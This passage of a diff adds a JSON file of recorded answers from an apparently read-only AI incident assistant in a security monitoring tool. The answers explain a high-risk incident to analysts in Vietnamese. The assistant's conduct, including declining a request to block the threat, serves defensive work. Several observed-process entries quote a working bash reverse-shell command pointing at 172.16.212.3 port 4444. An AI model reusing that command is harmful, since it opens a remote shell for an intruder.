@@ -1,0 +1,6130 @@
+[
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Sự cố này là gì?",
+  "total_s": 6.28,
+  "status": "COMPLETED",
+  "tier": "3",
+  "intents": [
+   "general"
+  ],
+  "conclusion": "Detection Engine ghi nhận mức risk score high là 74.0/100 cho sự cố này. Hệ thống ghi nhận các tiến trình và một kết nối mạng TCP tới địa chỉ IP ngoài.",
+  "recommendations": [
+   {
+    "text": "Kiểm tra lại các tiến trình và kết nối mạng liên quan trong cửa sổ sự cố.",
+    "requires_approval": true
+   },
+   {
+    "text": "Xem xét thực hiện các hành động ứng phó phù hợp nếu cần thiết.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": null,
+  "providers": [
+   "gemini"
+  ],
+  "result": {
+   "tier": "3",
+   "intents": [
+    "general"
+   ],
+   "attempts": 1,
+   "entities": {},
+   "question": "Sự cố này là gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Detection Engine ghi nhận mức risk score high là 74.0/100 cho sự cố này. Hệ thống ghi nhận các tiến trình và một kết nối mạng TCP tới địa chỉ IP ngoài.",
+   "model_name": "gemini-flash-lite-latest",
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": null,
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Kiểm tra lại các tiến trình và kết nối mạng liên quan trong cửa sổ sự cố.",
+     "requires_approval": true
+    },
+    {
+     "text": "Xem xét thực hiện các hành động ứng phó phù hợp nếu cần thiết.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "AI_INFERENCE",
+   "residual_question": "Sự cố này là gì?",
+   "validation_results": [
+    {
+     "label": "Đúng schema JSON",
+     "detail": "Có đủ các trường bắt buộc.",
+     "passed": true,
+     "check_id": "schema"
+    },
+    {
+     "label": "Chỉ trích dẫn dữ kiện có thật",
+     "detail": "Trích dẫn 3 dữ kiện hợp lệ.",
+     "passed": true,
+     "check_id": "fact_ids_exist"
+    },
+    {
+     "label": "Điểm khớp Detection Engine",
+     "detail": "Mọi con số điểm trong kết luận đều lấy từ Detection Engine.",
+     "passed": true,
+     "check_id": "score_from_engine"
+    },
+    {
+     "label": "Mã bằng chứng tồn tại trong sự cố",
+     "detail": "7 mã bằng chứng đều thuộc sự cố.",
+     "passed": true,
+     "check_id": "evidence_ids_exist"
+    },
+    {
+     "label": "Không khẳng định thực thi khi thiếu bằng chứng",
+     "detail": "Không đồng nhất HTTP failure hoặc scan thành thực thi RCE nếu thiếu tiến trình chứng minh.",
+     "passed": true,
+     "check_id": "no_unproven_execution"
+    },
+    {
+     "label": "Không gán quyền root nếu thiếu UID=0",
+     "detail": "Chưa có bằng chứng UID=0; không khẳng định đặc quyền root.",
+     "passed": true,
+     "check_id": "root_privilege_guard"
+    },
+    {
+     "label": "Không tuyên bố đã thực hiện ứng phó",
+     "detail": "Không tuyên bố hành động ứng phó chưa diễn ra.",
+     "passed": true,
+     "check_id": "no_action_claim"
+    },
+    {
+     "label": "Loại tấn công có bằng chứng",
+     "detail": "Mọi loại tấn công được nêu đều có bằng chứng (hoặc được nêu để bác bỏ).",
+     "passed": true,
+     "check_id": "attack_class_supported"
+    }
+   ],
+   "conclusion_sentences": [
+    {
+     "text": "Detection Engine ghi nhận mức risk score high là 74.0/100 cho sự cố này. Hệ thống ghi nhận các tiến trình và một kết nối mạng TCP tới địa chỉ IP ngoài.",
+     "intent": "general",
+     "source": "AI_INFERENCE",
+     "fact_ids": [
+      "F1",
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": []
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Nó nguy hiểm cỡ nào?",
+  "total_s": 4.15,
+  "status": "COMPLETED",
+  "tier": "3",
+  "intents": [
+   "general"
+  ],
+  "conclusion": "Detection Engine ghi nhận risk score 74.0/100, mức high với 5 tiến trình và 1 kết nối mạng TCP 172.16.212.4 tới 172.16.212.3:4444. Chưa có hành động ứng phó nào được thực hiện cho sự cố này.",
+  "recommendations": [
+   {
+    "text": "Kiểm tra lại các tiến trình và kết nối mạng liên quan.",
+    "requires_approval": true
+   },
+   {
+    "text": "Xem xét thực hiện các hành động ứng phó phù hợp.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": null,
+  "providers": [
+   "gemini"
+  ],
+  "result": {
+   "tier": "3",
+   "intents": [
+    "general"
+   ],
+   "attempts": 1,
+   "entities": {
+    "ip": [
+     "172.16.212.4",
+     "172.16.212.3"
+    ]
+   },
+   "question": "Nó nguy hiểm cỡ nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Detection Engine ghi nhận risk score 74.0/100, mức high với 5 tiến trình và 1 kết nối mạng TCP 172.16.212.4 tới 172.16.212.3:4444. Chưa có hành động ứng phó nào được thực hiện cho sự cố này.",
+   "model_name": "gemini-flash-lite-latest",
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": null,
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Kiểm tra lại các tiến trình và kết nối mạng liên quan.",
+     "requires_approval": true
+    },
+    {
+     "text": "Xem xét thực hiện các hành động ứng phó phù hợp.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "AI_INFERENCE",
+   "residual_question": "Nó nguy hiểm cỡ nào?",
+   "validation_results": [
+    {
+     "label": "Đúng schema JSON",
+     "detail": "Có đủ các trường bắt buộc.",
+     "passed": true,
+     "check_id": "schema"
+    },
+    {
+     "label": "Chỉ trích dẫn dữ kiện có thật",
+     "detail": "Trích dẫn 4 dữ kiện hợp lệ.",
+     "passed": true,
+     "check_id": "fact_ids_exist"
+    },
+    {
+     "label": "Điểm khớp Detection Engine",
+     "detail": "Mọi con số điểm trong kết luận đều lấy từ Detection Engine.",
+     "passed": true,
+     "check_id": "score_from_engine"
+    },
+    {
+     "label": "Mã bằng chứng tồn tại trong sự cố",
+     "detail": "7 mã bằng chứng đều thuộc sự cố.",
+     "passed": true,
+     "check_id": "evidence_ids_exist"
+    },
+    {
+     "label": "Không khẳng định thực thi khi thiếu bằng chứng",
+     "detail": "Không đồng nhất HTTP failure hoặc scan thành thực thi RCE nếu thiếu tiến trình chứng minh.",
+     "passed": true,
+     "check_id": "no_unproven_execution"
+    },
+    {
+     "label": "Không gán quyền root nếu thiếu UID=0",
+     "detail": "Chưa có bằng chứng UID=0; không khẳng định đặc quyền root.",
+     "passed": true,
+     "check_id": "root_privilege_guard"
+    },
+    {
+     "label": "Không tuyên bố đã thực hiện ứng phó",
+     "detail": "Không tuyên bố hành động ứng phó chưa diễn ra.",
+     "passed": true,
+     "check_id": "no_action_claim"
+    },
+    {
+     "label": "Loại tấn công có bằng chứng",
+     "detail": "Mọi loại tấn công được nêu đều có bằng chứng (hoặc được nêu để bác bỏ).",
+     "passed": true,
+     "check_id": "attack_class_supported"
+    }
+   ],
+   "conclusion_sentences": [
+    {
+     "text": "Detection Engine ghi nhận risk score 74.0/100, mức high với 5 tiến trình và 1 kết nối mạng TCP 172.16.212.4 tới 172.16.212.3:4444. Chưa có hành động ứng phó nào được thực hiện cho sự cố này.",
+     "intent": "general",
+     "source": "AI_INFERENCE",
+     "fact_ids": [
+      "F1",
+      "F5",
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": []
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Kẻ tấn công vào bằng đường nào?",
+  "total_s": 3.1,
+  "status": "COMPLETED",
+  "tier": "3",
+  "intents": [
+   "general"
+  ],
+  "conclusion": "Bằng chứng cho thấy kẻ tấn công đã sử dụng kết nối mạng TCP từ 172.16.212.4 đến 172.16.212.3:4444 thông qua tiến trình bash ngược.",
+  "recommendations": [
+   {
+    "text": "Kiểm tra chi tiết các tiến trình và kết nối mạng liên quan.",
+    "requires_approval": true
+   },
+   {
+    "text": "Thực hiện các hành động ứng phó cần thiết.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": null,
+  "providers": [
+   "gemini"
+  ],
+  "result": {
+   "tier": "3",
+   "intents": [
+    "general"
+   ],
+   "attempts": 1,
+   "entities": {
+    "ip": [
+     "172.16.212.4",
+     "172.16.212.3"
+    ]
+   },
+   "question": "Kẻ tấn công vào bằng đường nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Bằng chứng cho thấy kẻ tấn công đã sử dụng kết nối mạng TCP từ 172.16.212.4 đến 172.16.212.3:4444 thông qua tiến trình bash ngược.",
+   "model_name": "gemini-flash-lite-latest",
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": null,
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Kiểm tra chi tiết các tiến trình và kết nối mạng liên quan.",
+     "requires_approval": true
+    },
+    {
+     "text": "Thực hiện các hành động ứng phó cần thiết.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "AI_INFERENCE",
+   "residual_question": "Kẻ tấn công vào bằng đường nào?",
+   "validation_results": [
+    {
+     "label": "Đúng schema JSON",
+     "detail": "Có đủ các trường bắt buộc.",
+     "passed": true,
+     "check_id": "schema"
+    },
+    {
+     "label": "Chỉ trích dẫn dữ kiện có thật",
+     "detail": "Trích dẫn 2 dữ kiện hợp lệ.",
+     "passed": true,
+     "check_id": "fact_ids_exist"
+    },
+    {
+     "label": "Điểm khớp Detection Engine",
+     "detail": "Mọi con số điểm trong kết luận đều lấy từ Detection Engine.",
+     "passed": true,
+     "check_id": "score_from_engine"
+    },
+    {
+     "label": "Mã bằng chứng tồn tại trong sự cố",
+     "detail": "6 mã bằng chứng đều thuộc sự cố.",
+     "passed": true,
+     "check_id": "evidence_ids_exist"
+    },
+    {
+     "label": "Không khẳng định thực thi khi thiếu bằng chứng",
+     "detail": "Không đồng nhất HTTP failure hoặc scan thành thực thi RCE nếu thiếu tiến trình chứng minh.",
+     "passed": true,
+     "check_id": "no_unproven_execution"
+    },
+    {
+     "label": "Không gán quyền root nếu thiếu UID=0",
+     "detail": "Chưa có bằng chứng UID=0; không khẳng định đặc quyền root.",
+     "passed": true,
+     "check_id": "root_privilege_guard"
+    },
+    {
+     "label": "Không tuyên bố đã thực hiện ứng phó",
+     "detail": "Không tuyên bố hành động ứng phó chưa diễn ra.",
+     "passed": true,
+     "check_id": "no_action_claim"
+    },
+    {
+     "label": "Loại tấn công có bằng chứng",
+     "detail": "Mọi loại tấn công được nêu đều có bằng chứng (hoặc được nêu để bác bỏ).",
+     "passed": true,
+     "check_id": "attack_class_supported"
+    }
+   ],
+   "conclusion_sentences": [
+    {
+     "text": "Bằng chứng cho thấy kẻ tấn công đã sử dụng kết nối mạng TCP từ 172.16.212.4 đến 172.16.212.3:4444 thông qua tiến trình bash ngược.",
+     "intent": "general",
+     "source": "AI_INFERENCE",
+     "fact_ids": [
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": []
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Giờ tôi nên làm gì?",
+  "total_s": 4.27,
+  "status": "COMPLETED",
+  "tier": "3",
+  "intents": [
+   "general"
+  ],
+  "conclusion": "Detection Engine ghi nhận risk score 74.0/100, mức high, với các tiến trình và kết nối mạng liên quan đến sự cố.",
+  "recommendations": [
+   {
+    "text": "Kiểm tra lại các tiến trình và kết nối mạng trong cửa sổ sự cố.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": null,
+  "providers": [
+   "gemini"
+  ],
+  "result": {
+   "tier": "3",
+   "intents": [
+    "general"
+   ],
+   "attempts": 1,
+   "entities": {},
+   "question": "Giờ tôi nên làm gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Detection Engine ghi nhận risk score 74.0/100, mức high, với các tiến trình và kết nối mạng liên quan đến sự cố.",
+   "model_name": "gemini-flash-lite-latest",
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F3",
+     "certainty": "OBSERVED",
+     "statement": "Bằng chứng trong cửa sổ sự cố: 0 HTTP, 0 xác thực, 5 tiến trình, 1 kết nối mạng.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": null,
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Kiểm tra lại các tiến trình và kết nối mạng trong cửa sổ sự cố.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "AI_INFERENCE",
+   "residual_question": "Giờ tôi nên làm gì?",
+   "validation_results": [
+    {
+     "label": "Đúng schema JSON",
+     "detail": "Có đủ các trường bắt buộc.",
+     "passed": true,
+     "check_id": "schema"
+    },
+    {
+     "label": "Chỉ trích dẫn dữ kiện có thật",
+     "detail": "Trích dẫn 4 dữ kiện hợp lệ.",
+     "passed": true,
+     "check_id": "fact_ids_exist"
+    },
+    {
+     "label": "Điểm khớp Detection Engine",
+     "detail": "Mọi con số điểm trong kết luận đều lấy từ Detection Engine.",
+     "passed": true,
+     "check_id": "score_from_engine"
+    },
+    {
+     "label": "Mã bằng chứng tồn tại trong sự cố",
+     "detail": "7 mã bằng chứng đều thuộc sự cố.",
+     "passed": true,
+     "check_id": "evidence_ids_exist"
+    },
+    {
+     "label": "Không khẳng định thực thi khi thiếu bằng chứng",
+     "detail": "Không đồng nhất HTTP failure hoặc scan thành thực thi RCE nếu thiếu tiến trình chứng minh.",
+     "passed": true,
+     "check_id": "no_unproven_execution"
+    },
+    {
+     "label": "Không gán quyền root nếu thiếu UID=0",
+     "detail": "Chưa có bằng chứng UID=0; không khẳng định đặc quyền root.",
+     "passed": true,
+     "check_id": "root_privilege_guard"
+    },
+    {
+     "label": "Không tuyên bố đã thực hiện ứng phó",
+     "detail": "Không tuyên bố hành động ứng phó chưa diễn ra.",
+     "passed": true,
+     "check_id": "no_action_claim"
+    },
+    {
+     "label": "Loại tấn công có bằng chứng",
+     "detail": "Mọi loại tấn công được nêu đều có bằng chứng (hoặc được nêu để bác bỏ).",
+     "passed": true,
+     "check_id": "attack_class_supported"
+    }
+   ],
+   "conclusion_sentences": [
+    {
+     "text": "Detection Engine ghi nhận risk score 74.0/100, mức high, với các tiến trình và kết nối mạng liên quan đến sự cố.",
+     "intent": "general",
+     "source": "AI_INFERENCE",
+     "fact_ids": [
+      "F1",
+      "F3",
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": []
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Chặn nó lại giúp tôi.",
+  "total_s": 1.09,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "action_request"
+  ],
+  "conclusion": "Đây là trợ lý chỉ đọc, không thực hiện hành động. Mở Trợ lý ứng phó AI để tạo đề xuất và phê duyệt.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "action_request"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Chặn nó lại giúp tôi.",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Đây là trợ lý chỉ đọc, không thực hiện hành động. Mở Trợ lý ứng phó AI để tạo đề xuất và phê duyệt.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "action.request"
+   ],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Đây là trợ lý chỉ đọc, không thực hiện hành động. Mở Trợ lý ứng phó AI để tạo đề xuất và phê duyệt.",
+     "intent": "action.request",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F5"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "hệ thống bị cái gì vậy?",
+  "total_s": 2.11,
+  "status": "COMPLETED",
+  "tier": "3",
+  "intents": [
+   "general"
+  ],
+  "conclusion": "Hệ thống ghi nhận risk score 74.0/100 ở mức high và phát hiện kết nối mạng cùng các tiến trình liên quan.",
+  "recommendations": [
+   {
+    "text": "Kiểm tra lại các tiến trình và kết nối mạng được ghi nhận.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": null,
+  "providers": [
+   "gemini"
+  ],
+  "result": {
+   "tier": "3",
+   "intents": [
+    "general"
+   ],
+   "attempts": 1,
+   "entities": {},
+   "question": "hệ thống bị cái gì vậy?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Hệ thống ghi nhận risk score 74.0/100 ở mức high và phát hiện kết nối mạng cùng các tiến trình liên quan.",
+   "model_name": "gemini-flash-lite-latest",
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
